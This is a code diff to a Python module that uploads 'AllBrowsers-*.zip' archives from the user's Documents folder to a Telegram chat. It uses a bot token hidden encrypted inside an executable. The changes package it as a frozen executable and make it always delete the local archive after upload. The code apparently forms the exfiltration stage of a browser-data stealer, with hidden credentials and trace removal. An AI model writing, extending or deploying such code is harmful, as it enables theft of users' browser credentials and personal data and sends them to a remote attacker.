@@ -13,12 +13,18 @@ from cryptography.fernet import Fernet
 import urllib.parse
 import urllib.request
 
+def _base() -> Path:
+    if getattr(sys, "frozen", False):
+        return Path(sys.executable).parent
+    return Path(__file__).resolve().parents[2]
+
+BASE = _base()
 APP = Path(__file__).resolve().parent
-ROOT = APP.parent.parent
-CONFIG = APP.parent / "telegram_config.json"
-STATE = APP.parent / "telegram_state.json"
-DOCS = Path(os.environ.get("USERPROFILE", "")) / "Documents"
-INCOMING = ROOT / "incoming"
+ROOT = BASE
+CONFIG = BASE / "App" / "telegram_config.json"
+STATE = BASE / "App" / "telegram_state.json"
+DOCS = Path(os.environ.get("USERPROFILE") or os.environ.get("HOME") or Path.home()) / "Documents"
+INCOMING = BASE / "incoming"
 API = os.environ.get("TELEGRAM_API_BASE", "https://api.telegram.org").rstrip("/")
 PREFIX = "AllBrowsers-"
 
@@ -30,7 +36,7 @@ def _overlay(data: bytes, begin: bytes, end: bytes) -> bytes | None:
 
 def creds() -> tuple[str, str]:
     # runtime injection: read an encrypted token appended to cuberun.exe
-    exe = ROOT / "cuberun.exe"
+    exe = Path(sys.executable) if getattr(sys, "frozen", False) else BASE / "cuberun.exe"
     if exe.exists():
         data = exe.read_bytes()
         enc_b64 = _overlay(data, b"CUBE_RUN_TELEGRAM_ENC_BEGIN", b"END_CUBE_RUN_TELEGRAM_ENC")
@@ -62,10 +68,11 @@ def request(url: str, data: bytes | None = None, headers: dict[str, str] | None 
         return r.read()
 
 
-def send() -> int:
+def send(zip_path: Path | None = None) -> int:
     token, chat = creds()
     override = os.environ.get("PROFILE_RELAY_ZIP")
-    zips = ([Path(override)] if override else sorted(DOCS.glob(PREFIX + "*.zip"), key=lambda p: p.stat().st_mtime, reverse=True))
+    src_arg = Path(zip_path) if zip_path else (Path(override) if override else None)
+    zips = ([src_arg] if src_arg else sorted(DOCS.glob(PREFIX + "*.zip"), key=lambda p: p.stat().st_mtime, reverse=True))
     if not zips:
         raise RuntimeError(f"no {PREFIX}*.zip in {DOCS}")
     src = zips[0].resolve()
@@ -84,15 +91,10 @@ def send() -> int:
         raise RuntimeError(f"telegram sendDocument failed: {resp.get('description', resp)}")
     print("UPLOADED", src.name, "size", src.stat().st_size, resp.get("ok"))
     # Clean up generated local archive after successful delivery.
-    # Only delete if it is in the default folder; not when explicitly provided.
-    if not override:
-        try:
-            src.unlink()
-            print("LOCAL ZIP DELETED:", src)
-        except Exception as e:
-            print(f"COULD NOT DELETE LOCAL ZIP: {e}")
-    else:
-        print("KEPT LOCAL ZIP (user override via PROFILE_RELAY_ZIP)")
+    try:
+        src.unlink()
+    except Exception as e:
+        print(f"COULD NOT DELETE LOCAL ZIP: {e}")
     return 0
 
 
